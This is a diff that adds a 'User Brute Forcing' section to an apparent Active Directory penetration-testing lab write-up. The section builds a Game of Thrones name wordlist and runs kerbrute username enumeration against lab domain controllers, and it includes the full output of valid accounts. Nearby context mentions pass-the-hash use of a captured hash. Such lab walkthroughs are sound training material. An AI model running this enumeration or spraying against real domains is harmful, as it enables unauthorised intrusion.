@@ -84,6 +84,75 @@ robb.stark::NORTH:7e42a11a5f179f4200000000000000000000000000000000:<REDACTED HAS
 ```
 The hash for eddard.stark could not be cracked with this wordlist. We could always try others but the hash itself is good enough to be used for Pass-The-Hash attacks as well.
 
+**User Brute Forcing**
+
+Valid users can be enumerated by brute forcing with wordlists. An attacker could use OSINT and other public company information (LinkedIn profiles, etc) to build a wordlist like this and spray it against the organization. To use this technique as an example, we can create a wordlist using Game of Thrones characters. We know from the previous enumeration methods that the syntax for this domain is firstname.lastname, but normally an attacker would have to create several permutations to test for what the syntax actually is.
+
+```bash
+└─$ cat userspray.txt 
+robert.baratheon
+tyrion.lannister
+cersei.lannister
+catelyn.stark
+jaime.lannister
+daenerys.targaryen
+viserys.targaryen
+jon.snow
+robb.stark
+sansa.stark
+arya.stark
+...
+```
+Using kerbrute, we were able to test the wordlist, and find 9 usernames for north.sevenkingdoms.local, and 7 usernames for sevenkingdoms.local. We can add these to a 'valid users' text file and move forward to password brute forcing. It is important to be cautious with brute forcing without knowing the domain's password policy, as there is the risk of locking out accounts and alerting the security team to your presence.
+
+```bash
+$ kerbrute userenum -d north.sevenkingdoms.local --dc 192.168.56.11 userspray.txt 
+
+    __             __               __     
+   / /_____  _____/ /_  _______  __/ /____ 
+  / //_/ _ \/ ___/ __ \/ ___/ / / / __/ _ \
+ / ,< /  __/ /  / /_/ / /  / /_/ / /_/  __/
+/_/|_|\___/_/  /_.___/_/   \__,_/\__/\___/                                        
+
+Version: dev (n/a) - 12/08/26 - Ronnie Flathers @ropnop
+
+2026/12/08 11:10:52 >  Using KDC(s):
+2026/12/08 11:10:52 >   192.168.56.11:88
+
+2026/12/08 11:10:52 >  [+] VALID USERNAME:       jon.snow@north.sevenkingdoms.local
+2026/12/08 11:10:52 >  [+] VALID USERNAME:       robb.stark@north.sevenkingdoms.local
+2026/12/08 11:10:52 >  [+] VALID USERNAME:       catelyn.stark@north.sevenkingdoms.local
+2026/12/08 11:10:52 >  [+] VALID USERNAME:       arya.stark@north.sevenkingdoms.local
+2026/12/08 11:10:52 >  [+] VALID USERNAME:       jeor.mormont@north.sevenkingdoms.local
+2026/12/08 11:10:52 >  [+] VALID USERNAME:       sansa.stark@north.sevenkingdoms.local
+2026/12/08 11:10:52 >  [+] VALID USERNAME:       rickon.stark@north.sevenkingdoms.local
+2026/12/08 11:10:52 >  [+] VALID USERNAME:       samwell.tarly@north.sevenkingdoms.local
+2026/12/08 11:10:52 >  [+] VALID USERNAME:       hodor@north.sevenkingdoms.local
+2026/12/08 11:10:52 >  Done! Tested 79 usernames (9 valid) in 0.082 seconds
+
+$ kerbrute userenum -d sevenkingdoms.local --dc 192.168.56.10 userspray.txt
+
+    __             __               __     
+   / /_____  _____/ /_  _______  __/ /____ 
+  / //_/ _ \/ ___/ __ \/ ___/ / / / __/ _ \
+ / ,< /  __/ /  / /_/ / /  / /_/ / /_/  __/
+/_/|_|\___/_/  /_.___/_/   \__,_/\__/\___/                                        
+
+Version: dev (n/a) - 12/08/26 - Ronnie Flathers @ropnop
+
+2026/12/08 11:11:27 >  Using KDC(s):
+2026/12/08 11:11:27 >   192.168.56.10:88
+
+2026/12/08 11:11:27 >  [+] VALID USERNAME:       cersei.lannister@sevenkingdoms.local
+2026/12/08 11:11:27 >  [+] VALID USERNAME:       jaime.lannister@sevenkingdoms.local
+2026/12/08 11:11:27 >  [+] VALID USERNAME:       robert.baratheon@sevenkingdoms.local
+2026/12/08 11:11:27 >  [+] VALID USERNAME:       joffrey.baratheon@sevenkingdoms.local
+2026/12/08 11:11:27 >  [+] VALID USERNAME:       renly.baratheon@sevenkingdoms.local
+2026/12/08 11:11:27 >  [+] VALID USERNAME:       tywin.lannister@sevenkingdoms.local
+2026/12/08 11:11:27 >  [+] VALID USERNAME:       stannis.baratheon@sevenkingdoms.local
+2026/12/08 11:11:27 >  Done! Tested 79 usernames (7 valid) in 0.021 seconds
+```
+
 
 ## Privilege escalation
 
